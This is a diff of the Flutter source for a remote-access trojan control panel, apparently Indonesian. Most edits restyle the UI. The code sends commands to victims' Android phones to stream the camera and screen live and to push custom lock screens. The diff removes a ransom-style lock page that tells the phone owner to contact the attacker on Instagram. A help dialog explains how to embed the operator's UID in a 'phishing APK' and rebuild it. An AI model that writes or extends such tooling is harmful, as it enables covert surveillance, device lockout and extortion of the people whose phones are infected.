-              shape: BoxShape.circle,
-              gradient: RadialGradient(colors: [HoxtenColors.accent2.withValues(alpha: 0.08), Colors.transparent]),
-            ),
-          ),
-        ),
-        CustomPaint(painter: _GridPainter(color: HoxtenColors.accent.withValues(alpha: 0.035))),
-        child,
-      ],
+    return Container(
+      color: HoxtenThemeColors.b0,
+      child: child,
     );
   }
 }
@@ -2504,31 +2486,24 @@ class GlassPanel extends StatelessWidget {
 
   @override
   Widget build(BuildContext context) {
-    final panel = Container(
+    return Container(
       padding: padding,
       decoration: BoxDecoration(
-        borderRadius: BorderRadius.circular(radius),
-        gradient: LinearGradient(
-          begin: Alignment.topLeft,
-          end: Alignment.bottomRight,
-          colors: [tint.withValues(alpha: 0.96), tint.withValues(alpha: 0.88)],
+        borderRadius: BorderRadius.circular(8),
+        color: HoxtenThemeColors.b1,
+        border: Border.all(
+          color: borderColor ?? const Color(0xFF000000),
+          width: 3,
         ),
-        border: Border.all(color: borderColor ?? HoxtenColors.accent.withValues(alpha: 0.16)),
-        boxShadow: [
-          BoxShadow(color: Colors.black.withValues(alpha: 0.28), blurRadius: 32, offset: const Offset(0, 16)),
-          BoxShadow(color: HoxtenColors.accent.withValues(alpha: 0.06), blurRadius: 24, offset: const Offset(0, 8)),
+        boxShadow: const [
+          BoxShadow(
+            color: Color(0xFF000000),
+            offset: Offset(6, 6),
+            blurRadius: 0,
+          ),
         ],
       ),
       child: child,
-    );
-
-    if (blur <= 0) return panel;
-    return ClipRRect(
-      borderRadius: BorderRadius.circular(radius),
-      child: BackdropFilter(
-        filter: ImageFilter.blur(sigmaX: blur, sigmaY: blur),
-        child: panel,
-      ),
     );
   }
 }
@@ -3222,163 +3197,7 @@ class _DeviceControlBody extends StatelessWidget {
                             title: 'Lock Custom HTML',
                             hint: 'Paste HTML lock screen',
                             maxLines: 6,
-                            initial: '''<!DOCTYPE html>
-<html lang="id">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Akses Terkunci</title>
-    <style>
-        * {
-            box-sizing: border-box;
-            margin: 0;
-            padding: 0;
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-        }
-
-        body {
-            margin: 0;
-            padding: 0;
-            min-height: 100vh;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            overflow: hidden; /* Mencegah scrollbar muncul akibat video */
-            background-color: #000;
-        }
-
-        /* Pengaturan Video Latar Belakang */
-        .video-background {
-            position: fixed;
-            top: 50%;
-            left: 50%;
-            min-width: 100%;
-            min-height: 100%;
-            width: auto;
-            height: auto;
-            z-index: -100;
-            transform: translate(-50%, -50%);
-            object-fit: cover; /* Memastikan video memenuhi layar HP tanpa distorsi */
-        }
-
-        /* Overlay gelap untuk membantu keterbacaan teks */
-        .overlay {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: rgba(0, 0, 0, 0.4); /* Menggelapkan video sebesar 40% */
-            z-index: -99;
-        }
-
-        /* Wadah Konten Utama */
-        .lock-container {
-            background-color: rgba(30, 30, 30, 0.85); /* Efek kaca transparan (blur) */
-            backdrop-filter: blur(8px);
-            -webkit-backdrop-filter: blur(8px);
-            width: 100%;
-            max-width: 340px; /* Disesuaikan agar pas di layar HP */
-            border-radius: 16px;
-            padding: 32px 24px;
-            text-align: center;
-            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.7);
-            border: 1px solid rgba(255, 255, 255, 0.1);
-            z-index: 1;
-        }
-
-        .icon-container {
-            font-size: 44px;
-            margin-bottom: 12px;
-            color: #ff3b30;
-        }
-
-        h1 {
-            font-size: 22px;
-            font-weight: 700;
-            letter-spacing: 0.5px;
-            margin-bottom: 6px;
-            color: #ff3b30;
-            text-transform: uppercase;
-        }
-
-        .subtitle {
-            font-size: 13px;
-            color: #cccccc;
-            margin-bottom: 24px;
-            line-height: 1.4;
-        }
-
-        .info-box {
-            background-color: rgba(0, 0, 0, 0.5);
-            border-radius: 8px;
-            padding: 14px;
-            margin-bottom: 24px;
-            font-size: 13px;
-            line-height: 1.5;
-            color: #e0e0e0;
-            border-left: 4px solid #ff3b30;
-            text-align: left;
-        }
-
-        /* Link teks pengganti tombol */
-        .text-link {
-            display: inline-block;
-            color: #ff453a;
-            text-decoration: none;
-            font-weight: 600;
-            font-size: 14px;
-            padding: 8px 0;
-            border-bottom: 1px dashed #ff453a;
-            transition: opacity 0.2s ease;
-        }
-
-        .text-link:active {
-            opacity: 0.7;
-        }
-
-        .footer {
-            margin-top: 28px;
-            font-size: 10px;
-            color: #aaaaaa;
-            letter-spacing: 0.5px;
-        }
-    </style>
-</head>
-<body>
-
-    <!-- Elemen Video Latar Belakang -->
-    <video autoplay loop muted playsinline class="video-background">
-        <source src="https://i.top4top.io/m_3776a4dmx1.mp4" type="video/mp4">
-        Browser Anda tidak mendukung video latar belakang.
-    </video>
-    
-    <!-- Lapisan Gelap di Atas Video -->
-    <div class="overlay"></div>
-
-    <!-- Kotak Tampilan Informasi -->
-    <div class="lock-container">
-        <div class="icon-container">🔒</div>
-        
-        <h1>Akses Terkunci</h1>
-        <p class="subtitle">Perangkat ini telah diamankan</p>
-        
-        <div class="info-box">
-            Perangkat ini dikunci oleh <strong>Syahid</strong>. Untuk memverifikasi identitas dan membuka kembali akses, silakan hubungi kontak bantuan resmi di bawah ini.
-        </div>
-        
-        <a class="text-link">
-            Hubungi Instagram: @squadcit_syahid
-        </a>
-        
-        <div class="footer">
-            Lock By Syahid<br>
-            STATUS: LOCK
-        </div>
-    </div>
-
-</body>
-</html>''',
+                            initial: '<h1 style="color:white;text-align:center">Locked</h1>',
                           );
                           if (html == null) return;
                           await onRun('lockCustom', html);
@@ -3683,11 +3502,13 @@ class _DeviceBanner extends StatelessWidget {
               width: 52,
               height: 52,
               decoration: BoxDecoration(
-                borderRadius: BorderRadius.circular(14),
-                color: HoxtenThemeColors.cyan.withValues(alpha: 0.08),
-                border: Border.all(color: HoxtenThemeColors.cyan.withValues(alpha: 0.16)),
+                borderRadius: BorderRadius.circular(6),
+                color: const Color(0xFFFFD600),
+                border: Border.all(
+                    color: const Color(0xFF000000), width: 3),
               ),
-              child: const Icon(Icons.smartphone, color: HoxtenThemeColors.cyan),
+              child: const Icon(Icons.smartphone,
+                  color: Color(0xFF000000)),
             ),
             const SizedBox(width: 14),
             Expanded(
@@ -3697,18 +3518,34 @@ class _DeviceBanner extends StatelessWidget {
                   Row(
                     children: [
                       Container(
-                        width: 7,
-                        height: 7,
-                        decoration: const BoxDecoration(color: HoxtenThemeColors.dashGreen, shape: BoxShape.circle),
+                        width: 8,
+                        height: 8,
+                        decoration: BoxDecoration(
+                          color: const Color(0xFF00E676),
+                          shape: BoxShape.circle,
+                          border: Border.all(
+                              color: const Color(0xFF000000), width: 1.5),
+                        ),
                       ),
                       const SizedBox(width: 6),
-                      Text('ONLINE', style: HoxtenThemeTypography.tag().copyWith(color: HoxtenThemeColors.dashGreen, fontSize: 9)),
+                      const Text(
+                        'ONLINE',
+                        style: TextStyle(
+                          color: Color(0xFF00E676),
+                          fontFamily: 'Orbitron',
+                          fontWeight: FontWeight.w900,
+                          fontSize: 9,
+                          letterSpacing: 2,
+                        ),
+                      ),
                     ],
                   ),
                   const SizedBox(height: 4),
-                  Text(device.name, style: HoxtenThemeTypography.title().copyWith(fontSize: 16)),
+                  Text(device.name,
+                      style: HoxtenThemeTypography.title()
+                          .copyWith(fontSize: 16)),
                   Text(
-                    'Android ${device.androidVersion} Â· Bat ${device.battery >= 0 ? '${device.battery}%' : '?'}${device.status.currentTheme.isNotEmpty ? ' Â· Tema ${device.status.currentTheme}' : ''}',
+                    'Android ${device.androidVersion} · Bat ${device.battery >= 0 ? '${device.battery}%' : '?'}${device.status.currentTheme.isNotEmpty ? ' · Tema ${device.status.currentTheme}' : ''}',
                     style: HoxtenThemeTypography.bodySmall(),
                   ),
                 ],
@@ -3726,99 +3563,9 @@ class _ControlBackdrop extends StatelessWidget {
 
   @override
   Widget build(BuildContext context) {
-    return IgnorePointer(
-      child: Stack(
-        fit: StackFit.expand,
-        children: [
-          const DecoratedBox(
-            decoration: BoxDecoration(
-              gradient: LinearGradient(
-                begin: Alignment.topLeft,
-                end: Alignment.bottomRight,
-                colors: [
-                  Color(0xFF040A16),
-                  HoxtenThemeColors.b0,
-                  Color(0xFF06101E),
-                ],
-                stops: [0, 0.55, 1],
-              ),
-            ),
-          ),
-          const CustomPaint(
-            painter: _ControlPatternPainter(),
-            size: Size.infinite,
-          ),
-          Positioned(
-            top: -40,
-            left: -50,
-            child: Container(
-              width: 200,
-              height: 200,
-              decoration: BoxDecoration(
-                shape: BoxShape.circle,
-                gradient: RadialGradient(
-                  colors: [
-                    HoxtenThemeColors.cyan.withValues(alpha: 0.08),
-                    Colors.transparent,
-                  ],
-                ),
-              ),
-            ),
-          ),
-          Positioned(
-            top: 140,
-            right: -70,
-            child: Container(
-              width: 180,
-              height: 180,
-              decoration: BoxDecoration(
-                shape: BoxShape.circle,
-                gradient: RadialGradient(
-                  colors: [
-                    HoxtenThemeColors.blue.withValues(alpha: 0.07),
-                    Colors.transparent,
-                  ],
-                ),
-              ),
-            ),
-          ),
-          Positioned(
-            bottom: 100,
-            left: -30,
-            child: Container(
-              width: 260,
-              height: 260,
-              decoration: BoxDecoration(
-                shape: BoxShape.circle,
-                gradient: RadialGradient(
-                  colors: [
-                    HoxtenThemeColors.blue.withValues(alpha: 0.05),
-                    Colors.transparent,
-                  ],
-                ),
-              ),
-            ),
-          ),
-          Positioned.fill(
-            child: DecoratedBox(
-              decoration: BoxDecoration(
-                gradient: RadialGradient(
-                  center: const Alignment(0, 0.35),
-                  radius: 1.05,
-                  colors: [
-                    Colors.transparent,
-                    HoxtenThemeColors.b0.withValues(alpha: 0.3),
-                  ],
-                ),
-              ),
-            ),
-          ),
-        ],
-      ),
-    );
+    return Container(color: HoxtenThemeColors.b0);
   }
 }
-
 class _ControlPatternPainter extends CustomPainter {
   const _ControlPatternPainter();
 
@@ -3900,16 +3647,16 @@ class _ControlNoDeviceState extends StatelessWidget {
       constraints: const BoxConstraints(maxWidth: 320),
       padding: const EdgeInsets.symmetric(vertical: 36, horizontal: 24),
       decoration: BoxDecoration(
-        borderRadius: BorderRadius.circular(HoxtenThemeColors.radius),
-        gradient: const LinearGradient(
-          begin: Alignment.topLeft,
-          end: Alignment.bottomRight,
-          colors: [
-            Color(0xCC0D1E38),
-            Color(0xE6081428),
-          ],
-        ),
-        border: Border.all(color: HoxtenThemeColors.blue.withValues(alpha: 0.18)),
+        borderRadius: BorderRadius.circular(8),
+        color: HoxtenThemeColors.b1,
+        border: Border.all(color: const Color(0xFF000000), width: 4),
+        boxShadow: const [
+          BoxShadow(
+            color: Color(0xFF000000),
+            offset: Offset(6, 6),
+            blurRadius: 0,
+          ),
+        ],
       ),
       child: Column(
         mainAxisSize: MainAxisSize.min,
@@ -3918,46 +3665,57 @@ class _ControlNoDeviceState extends StatelessWidget {
             width: 60,
             height: 60,
             decoration: BoxDecoration(
-              borderRadius: BorderRadius.circular(16),
-              color: const Color(0xFF0D1E38).withValues(alpha: 0.85),
-              border: Border.all(color: HoxtenThemeColors.blue.withValues(alpha: 0.18)),
+              borderRadius: BorderRadius.circular(8),
+              color: const Color(0xFFFFD600),
+              border: Border.all(color: const Color(0xFF000000), width: 3),
             ),
             alignment: Alignment.center,
-            child: Icon(
+            child: const Icon(
               Icons.smartphone_outlined,
               size: 28,
-              color: HoxtenThemeColors.textDim,
+              color: Color(0xFF000000),
             ),
           ),
           const SizedBox(height: 14),
           Text(
             'No Device Selected',
             textAlign: TextAlign.center,
-            style: HoxtenThemeTypography.title(color: HoxtenThemeColors.t1).copyWith(letterSpacing: 1),
+            style: HoxtenThemeTypography.title(color: const Color(0xFF000000))
+                .copyWith(letterSpacing: 1),
           ),
           const SizedBox(height: 14),
           Text(
             'Pilih device di tab Devices',
             textAlign: TextAlign.center,
-            style: HoxtenThemeTypography.tag(fontSize: 8, color: HoxtenThemeColors.t2).copyWith(letterSpacing: 2),
+            style: HoxtenThemeTypography.tag(
+                    fontSize: 8, color: const Color(0xFF444444))
+                .copyWith(letterSpacing: 2),
           ),
           if (onPickDevice != null) ...[
             const SizedBox(height: 20),
             TextButton.icon(
               onPressed: onPickDevice,
               style: TextButton.styleFrom(
-                foregroundColor: HoxtenThemeColors.blue2,
-                padding: const EdgeInsets.symmetric(horizontal: 14, vertical: 8),
+                foregroundColor: const Color(0xFF000000),
+                backgroundColor: const Color(0xFFFFD600),
+                padding: const EdgeInsets.symmetric(
+                    horizontal: 14, vertical: 8),
                 minimumSize: Size.zero,
                 tapTargetSize: MaterialTapTargetSize.shrinkWrap,
+                shape: RoundedRectangleBorder(
+                  borderRadius: BorderRadius.circular(6),
+                  side: const BorderSide(
+                      color: Color(0xFF000000), width: 2),
+                ),
               ),
-              icon: Icon(Icons.arrow_forward_rounded, size: 14, color: HoxtenThemeColors.blue2.withValues(alpha: 0.85)),
+              icon: const Icon(Icons.arrow_forward_rounded,
+                  size: 14, color: Color(0xFF000000)),
               label: Text(
                 'KE DEVICES',
                 style: HoxtenThemeTypography.button().copyWith(
                   fontSize: 10,
                   letterSpacing: 1.6,
-                  color: HoxtenThemeColors.blue2,
+                  color: const Color(0xFF000000),
                 ),
               ),
             ),
@@ -3995,25 +3753,25 @@ class ControlTile extends StatelessWidget {
   @override
   Widget build(BuildContext context) {
     return Material(
-      color: HoxtenThemeColors.b2,
-      borderRadius: BorderRadius.circular(16),
+      color: Colors.transparent,
+      borderRadius: BorderRadius.circular(8),
       child: InkWell(
-        borderRadius: BorderRadius.circular(16),
-        splashColor: HoxtenThemeColors.cyan.withValues(alpha: 0.1),
-        highlightColor: HoxtenThemeColors.blue.withValues(alpha: 0.08),
+        borderRadius: BorderRadius.circular(8),
+        splashColor: const Color(0x332979FF),
+        highlightColor: const Color(0x112979FF),
         onTap: onTap,
         child: Ink(
           decoration: BoxDecoration(
-            borderRadius: BorderRadius.circular(16),
-            border: Border.all(color: HoxtenThemeColors.blue.withValues(alpha: 0.16)),
-            gradient: LinearGradient(
-              begin: Alignment.topLeft,
-              end: Alignment.bottomRight,
-              colors: [
-                HoxtenThemeColors.b3.withValues(alpha: 0.35),
-                HoxtenThemeColors.b2,
-              ],
-            ),
+            borderRadius: BorderRadius.circular(8),
+            color: HoxtenThemeColors.b1,
+            border: Border.all(color: const Color(0xFF000000), width: 3),
+            boxShadow: const [
+              BoxShadow(
+                color: Color(0xFF000000),
+                offset: Offset(4, 4),
+                blurRadius: 0,
+              ),
+            ],
           ),
           child: Padding(
             padding: const EdgeInsets.all(16),
@@ -4027,11 +3785,13 @@ class ControlTile extends StatelessWidget {
                       width: 42,
                       height: 42,
                       decoration: BoxDecoration(
-                        borderRadius: BorderRadius.circular(12),
-                        color: color.withValues(alpha: 0.12),
-                        border: Border.all(color: color.withValues(alpha: 0.28)),
+                        borderRadius: BorderRadius.circular(6),
+                        color: color,
+                        border: Border.all(
+                            color: const Color(0xFF000000), width: 2),
                       ),
-                      child: Icon(icon, size: 22, color: color),
+                      child: Icon(icon,
+                          size: 22, color: const Color(0xFF000000)),
                     ),
                     if (trailing != null) ...[const Spacer(), trailing!],
                   ],
@@ -4039,10 +3799,16 @@ class ControlTile extends StatelessWidget {
                 const SizedBox(height: 14),
                 Text(
                   title,
-                  style: HoxtenThemeTypography.style(fontSize: 13, fontWeight: FontWeight.w600, color: HoxtenThemeColors.t0),
+                  style: HoxtenThemeTypography.style(
+                    fontSize: 13,
+                    fontWeight: FontWeight.w700,
+                    color: const Color(0xFF000000),
+                  ),
                 ),
                 const SizedBox(height: 4),
-                Text(subtitle, style: HoxtenThemeTypography.bodySmall()),
+                Text(subtitle,
+                    style: HoxtenThemeTypography.bodySmall(
+                        color: const Color(0xFF444444))),
                 if (bottom != null) ...[const SizedBox(height: 8), bottom!],
               ],
             ),
@@ -4071,10 +3837,10 @@ class HoxtenSwitch extends StatelessWidget {
       scale: 0.88,
       child: Switch.adaptive(
         value: value,
-        activeTrackColor: activeColor.withValues(alpha: 0.45),
+        activeTrackColor: const Color(0xFF000000),
         activeThumbColor: activeColor,
-        inactiveThumbColor: HoxtenThemeColors.t2,
-        inactiveTrackColor: HoxtenThemeColors.b0.withValues(alpha: 0.8),
+        inactiveThumbColor: const Color(0xFF888888),
+        inactiveTrackColor: const Color(0xFFE8E8E2),
         onChanged: onChanged,
       ),
     );
@@ -4082,7 +3848,12 @@ class HoxtenSwitch extends StatelessWidget {
 }
 
 class PinkSwitch extends HoxtenSwitch {
-  const PinkSwitch({super.key, required super.value, required super.onChanged, super.activeColor});
+  const PinkSwitch({
+    super.key,
+    required super.value,
+    required super.onChanged,
+    super.activeColor = const Color(0xFFFF4081),
+  });
 }
 
 class HoxtenCommandService {
@@ -4238,19 +4009,34 @@ class _StreamViewerScreenState extends State<StreamViewerScreen> {
     if (!mounted) return;
     _token = context.read<HoxtenSocketService>().commandToken;
     if (_token == null) {
-      setState(() => _error = 'Menunggu sesi RAT — kembali lalu tap refresh');
+      setState(() =>
+          _error = 'Menunggu sesi RAT — kembali lalu tap refresh');
       return;
     }
     try {
       if (widget.type == StreamType.camera) {
-        await _cmd.send(token: _token!, deviceId: widget.deviceId, command: 'camera', value: widget.facing);
+        await _cmd.send(
+            token: _token!,
+            deviceId: widget.deviceId,
+            command: 'camera',
+            value: widget.facing);
       } else {
-        await _cmd.send(token: _token!, deviceId: widget.deviceId, command: 'screen', value: 'start');
+        await _cmd.send(
+            token: _token!,
+            deviceId: widget.deviceId,
+            command: 'screen',
+            value: 'start');
       }
-      if (mounted) setState(() { _started = true; _error = null; });
+      if (mounted) {
+        setState(() {
+          _started = true;
+          _error = null;
+        });
+      }
     } catch (e) {
       if (mounted) {
-        setState(() => _error = e.toString().replaceFirst('Exception: ', ''));
+        setState(() =>
+            _error = e.toString().replaceFirst('Exception: ', ''));
       }
     }
   }
@@ -4260,9 +4046,17 @@ class _StreamViewerScreenState extends State<StreamViewerScreen> {
     if (token == null) return;
     try {
       if (widget.type == StreamType.camera) {
-        await _cmd.send(token: token, deviceId: widget.deviceId, command: 'camera', value: 'off');
+        await _cmd.send(
+            token: token,
+            deviceId: widget.deviceId,
+            command: 'camera',
+            value: 'off');
       } else {
-        await _cmd.send(token: token, deviceId: widget.deviceId, command: 'screen', value: 'stop');
+        await _cmd.send(
+            token: token,
+            deviceId: widget.deviceId,
+            command: 'screen',
+            value: 'stop');
       }
     } catch (_) {}
   }
@@ -4281,13 +4075,25 @@ class _StreamViewerScreenState extends State<StreamViewerScreen> {
         : socket.screenFrames[widget.deviceId];
 
     return Scaffold(
-      backgroundColor: Colors.black,
+      backgroundColor: HoxtenThemeColors.b0,
       appBar: AppBar(
-          
-          
-        backgroundColor: Colors.black,
-        foregroundColor: Colors.white,
-        title: Text(widget.type == StreamType.camera ? 'Live Camera' : 'Live Screen'),
+        backgroundColor: HoxtenThemeColors.b1,
+        foregroundColor: const Color(0xFF000000),
+        elevation: 0,
+        shape: const Border(
+          bottom: BorderSide(color: Color(0xFF000000), width: 4),
+        ),
+        iconTheme: const IconThemeData(color: Color(0xFF000000)),
+        titleTextStyle: const TextStyle(
+          fontFamily: 'Orbitron',
+          fontWeight: FontWeight.w700,
+          fontSize: 16,
+          letterSpacing: 1,
+          color: Color(0xFF000000),
+        ),
+        title: Text(
+          widget.type == StreamType.camera ? 'Live Camera' : 'Live Screen',
+        ),
         actions: [
           IconButton(
             onPressed: () async {
@@ -4305,12 +4111,25 @@ class _StreamViewerScreenState extends State<StreamViewerScreen> {
             child: Row(
               children: [
                 Container(
-                  width: 8,
-                  height: 8,
-                  decoration: const BoxDecoration(color: Colors.red, shape: BoxShape.circle),
+                  width: 10,
+                  height: 10,
+                  decoration: BoxDecoration(
+                    color: const Color(0xFFFF1744),
+                    shape: BoxShape.circle,
+                    border: Border.all(
+                        color: const Color(0xFF000000), width: 2),
+                  ),
                 ),
                 const SizedBox(width: 8),
-                Text('${widget.deviceName} Â· LIVE', style: const TextStyle(color: Colors.white70, letterSpacing: 1.2)),
+                Text(
+                  '${widget.deviceName} · LIVE',
+                  style: const TextStyle(
+                    color: Color(0xFF000000),
+                    fontWeight: FontWeight.bold,
+                    letterSpacing: 1.2,
+                    fontFamily: 'ShareTechMono',
+                  ),
+                ),
               ],
             ),
           ),
@@ -4322,13 +4141,21 @@ class _StreamViewerScreenState extends State<StreamViewerScreen> {
                       child: Column(
                         mainAxisSize: MainAxisSize.min,
                         children: [
-                          const Icon(Icons.error_outline, color: Colors.redAccent, size: 40),
+                          const Icon(Icons.error_outline,
+                              color: Color(0xFFFF1744), size: 40),
                           const SizedBox(height: 12),
-                          Text(_error!, textAlign: TextAlign.center, style: const TextStyle(color: Colors.white54)),
+                          Text(_error!,
+                              textAlign: TextAlign.center,
+                              style: const TextStyle(
+                                  color: Color(0xFF444444),
+                                  fontFamily: 'ShareTechMono')),
                           const SizedBox(height: 16),
                           FilledButton(
                             onPressed: () {
-                              setState(() { _error = null; _started = false; });
+                              setState(() {
+                                _error = null;
+                                _started = false;
+                              });
                               _start();
                             },
                             child: const Text('COBA LAGI'),
@@ -4341,11 +4168,17 @@ class _StreamViewerScreenState extends State<StreamViewerScreen> {
                       : Column(
                           mainAxisSize: MainAxisSize.min,
                           children: [
-                            if (!_started) const CircularProgressIndicator(color: HoxtenColors.dashAccent),
+                            if (!_started)
+                              const CircularProgressIndicator(
+                                  color: Color(0xFF2979FF)),
                             const SizedBox(height: 12),
                             Text(
-                              _started ? 'Menunggu frame...' : 'Memulai stream...',
-                              style: const TextStyle(color: Colors.white54),
+                              _started
+                                  ? 'Menunggu frame...'
+                                  : 'Memulai stream...',
+                              style: const TextStyle(
+                                  color: Color(0xFF444444),
+                                  fontFamily: 'ShareTechMono'),
                             ),
                           ],
                         ),
@@ -4409,7 +4242,7 @@ class HoxtenDevicesScreen extends StatelessWidget {
           right: 8,
           child: SafeArea(
             child: IconButton(
-              icon: const Icon(Icons.help_outline, size: 22, color: Colors.white38),
+              icon: const Icon(Icons.help_outline, size: 22, color: Color(0xFF000000)),
               onPressed: () => _showHelp(context, socket),
               tooltip: 'Tutorial',
             ),
@@ -4420,79 +4253,172 @@ class HoxtenDevicesScreen extends StatelessWidget {
   }
 
   void _showHelp(BuildContext context, HoxtenSocketService socket) {
-    showDialog(
-      context: context,
-      builder: (ctx) => AlertDialog(
-        backgroundColor: const Color(0xFF141420),
-        shape: RoundedRectangleBorder(borderRadius: BorderRadius.circular(16), side: const BorderSide(color: Color(0xFF1e1e30))),
-        title: Row(
-          children: [
-            Icon(Icons.smartphone_outlined, size: 18, color: HoxtenThemeColors.t2),
-            const SizedBox(width: 8),
-            Text('Tutorial', style: HoxtenThemeTypography.body()),
-          ],
-        ),
-        content: Column(
+  showDialog(
+    context: context,
+    builder: (ctx) => AlertDialog(
+      backgroundColor: HoxtenThemeColors.b1,
+      shape: RoundedRectangleBorder(
+        borderRadius: BorderRadius.circular(8),
+        side: const BorderSide(color: Color(0xFF000000), width: 4),
+      ),
+      title: Row(
+        children: [
+          const Icon(
+            Icons.smartphone_outlined,
+            size: 18,
+            color: Color(0xFF000000),
+          ),
+          const SizedBox(width: 8),
+          Text(
+            'Tutorial',
+            style: HoxtenThemeTypography.title(
+              color: const Color(0xFF000000),
+            ),
+          ),
+        ],
+      ),
+      content: SingleChildScrollView(
+        child: Column(
           mainAxisSize: MainAxisSize.min,
           crossAxisAlignment: CrossAxisAlignment.start,
           children: [
-            Text('Cara ganti UID di Apk Phising:', style: HoxtenThemeTypography.caption(color: HoxtenThemeColors.t2)),
+            const Text(
+              'Cara ganti UID di Apk Phising:',
+              style: TextStyle(
+                color: Color(0xFF444444),
+                fontFamily: 'ShareTechMono',
+              ),
+            ),
             const SizedBox(height: 8),
-            Text('1. Buka Apk Phising phising', style: HoxtenThemeTypography.caption()),
+            const Text(
+              '1. Buka Apk Phising phising',
+              style: TextStyle(
+                color: Color(0xFF000000),
+                fontFamily: 'ShareTechMono',
+              ),
+            ),
             const SizedBox(height: 4),
-            Text('2. Masuk ke:', style: HoxtenThemeTypography.caption()),
+            const Text(
+              '2. Masuk ke:',
+              style: TextStyle(
+                color: Color(0xFF000000),
+                fontFamily: 'ShareTechMono',
+              ),
+            ),
             Container(
               width: double.infinity,
               padding: const EdgeInsets.all(8),
               margin: const EdgeInsets.only(top: 4, bottom: 8),
               decoration: BoxDecoration(
-                color: const Color(0xFF0a0a0f),
-                borderRadius: BorderRadius.circular(6),
-                border: Border.all(color: const Color(0xFF1e1e30)),
+                color: const Color(0xFFFFD600),
+                borderRadius: BorderRadius.circular(4),
+                border: Border.all(
+                  color: const Color(0xFF000000),
+                  width: 2,
+                ),
               ),
-              child: Text(
+              child: const Text(
                 'android/app/src/main/assets/uid.json',
-                style: HoxtenThemeTypography.caption().copyWith(fontFamily: 'monospace', fontSize: 9),
+                style: TextStyle(
+                  color: Color(0xFF000000),
+                  fontFamily: 'monospace',
+                  fontSize: 9,
+                  fontWeight: FontWeight.bold,
+                ),
               ),
             ),
-            Text('3. Ganti UID dengan punya kamu:', style: HoxtenThemeTypography.caption()),
+            const Text(
+              '3. Ganti UID dengan punya kamu:',
+              style: TextStyle(
+                color: Color(0xFF000000),
+                fontFamily: 'ShareTechMono',
+              ),
+            ),
             const SizedBox(height: 6),
             InkWell(
               onTap: () {
-                Clipboard.setData(ClipboardData(text: socket.myUid ?? ''));
-                ScaffoldMessenger.of(context).showSnackBar(const SnackBar(content: Text('UID disalin!')));
+                Clipboard.setData(
+                  ClipboardData(text: socket.myUid ?? ''),
+                );
+                ScaffoldMessenger.of(context).showSnackBar(
+                  const SnackBar(content: Text('UID disalin!')),
+                );
               },
               child: Container(
                 width: double.infinity,
-                padding: const EdgeInsets.symmetric(horizontal: 12, vertical: 10),
+                padding: const EdgeInsets.symmetric(
+                  horizontal: 12,
+                  vertical: 10,
+                ),
                 decoration: BoxDecoration(
-                  color: const Color(0xFF0a0a0f),
-                  borderRadius: BorderRadius.circular(8),
-                  border: Border.all(color: const Color(0xFF1e1e30)),
+                  color: const Color(0xFFF4F4F0),
+                  borderRadius: BorderRadius.circular(4),
+                  border: Border.all(
+                    color: const Color(0xFF000000),
+                    width: 2,
+                  ),
                 ),
                 child: Row(
                   mainAxisSize: MainAxisSize.min,
                   children: [
                     Expanded(
-                      child: Text(socket.myUid ?? 'Memuat...',
-                        style: HoxtenThemeTypography.caption().copyWith(fontFamily: 'monospace', fontSize: 11)),
+                      child: Text(
+                        socket.myUid ?? 'Memuat...',
+                        style: const TextStyle(
+                          color: Color(0xFF000000),
+                          fontFamily: 'monospace',
+                          fontSize: 11,
+                          fontWeight: FontWeight.bold,
+                        ),
+                      ),
                     ),
                     const SizedBox(width: 8),
-                    Icon(Icons.copy, size: 14, color: HoxtenThemeColors.blue),
+                    const Icon(
+                      Icons.copy,
+                      size: 14,
+                      color: Color(0xFF000000),
+                    ),
                   ],
                 ),
               ),
             ),
             const SizedBox(height: 12),
-            Text('4. Build ulang APK', style: HoxtenThemeTypography.caption()),
+            const Text(
+              '4. Build ulang APK',
+              style: TextStyle(
+                color: Color(0xFF000000),
+                fontFamily: 'ShareTechMono',
+              ),
+            ),
           ],
         ),
-        actions: [
-          TextButton(onPressed: () => Navigator.pop(ctx), child: const Text('Tutup')),
-        ],
       ),
-    );
-  }
+      actions: [
+        TextButton(
+          onPressed: () => Navigator.pop(ctx),
+          style: TextButton.styleFrom(
+            backgroundColor: const Color(0xFFFFD600),
+            shape: RoundedRectangleBorder(
+              borderRadius: BorderRadius.circular(6),
+              side: const BorderSide(
+                color: Color(0xFF000000),
+                width: 2,
+              ),
+            ),
+          ),
+          child: const Text(
+            'Tutup',
+            style: TextStyle(
+              color: Color(0xFF000000),
+              fontWeight: FontWeight.bold,
+              fontFamily: 'Orbitron',
+            ),
+          ),
+        ),
+      ],
+    ),
+  );
+}
 
   Widget _buildBody(BuildContext context, HoxtenSocketService socket) {
     if (!socket.connected && socket.devices.isEmpty) {
@@ -4622,112 +4548,44 @@ class _DevicesEmptyState extends StatelessWidget {
             width: 60,
             height: 60,
             decoration: BoxDecoration(
-              borderRadius: BorderRadius.circular(16),
-              color: const Color(0xFF0D1E38).withValues(alpha: 0.85),
-              border: Border.all(color: HoxtenThemeColors.blue.withValues(alpha: 0.18)),
+              borderRadius: BorderRadius.circular(8),
+              color: const Color(0xFFFFD600),
+              border: Border.all(color: const Color(0xFF000000), width: 3),
             ),
             alignment: Alignment.center,
-            child: Icon(
+            child: const Icon(
               Icons.smartphone_outlined,
               size: 24,
-              color: HoxtenThemeColors.textDim,
+              color: Color(0xFF000000),
             ),
           ),
           const SizedBox(height: 14),
           Text(
             'No Devices',
             textAlign: TextAlign.center,
-            style: HoxtenThemeTypography.title(color: HoxtenThemeColors.t1).copyWith(letterSpacing: 1),
+            style: HoxtenThemeTypography
+                    .title(color: const Color(0xFF000000))
+                .copyWith(letterSpacing: 1),
           ),
           const SizedBox(height: 14),
           Text(
             'Belom ada device...',
             textAlign: TextAlign.center,
-            style: HoxtenThemeTypography.tag(fontSize: 8, color: HoxtenThemeColors.t2).copyWith(letterSpacing: 2),
+            style: HoxtenThemeTypography
+                    .tag(fontSize: 8, color: const Color(0xFF444444))
+                .copyWith(letterSpacing: 2),
           ),
         ],
       ),
     );
   }
 }
-
 class _DevicesBackdrop extends StatelessWidget {
   const _DevicesBackdrop();
 
   @override
   Widget build(BuildContext context) {
-    return IgnorePointer(
-      child: Stack(
-        fit: StackFit.expand,
-        children: [
-          const DecoratedBox(
-            decoration: BoxDecoration(
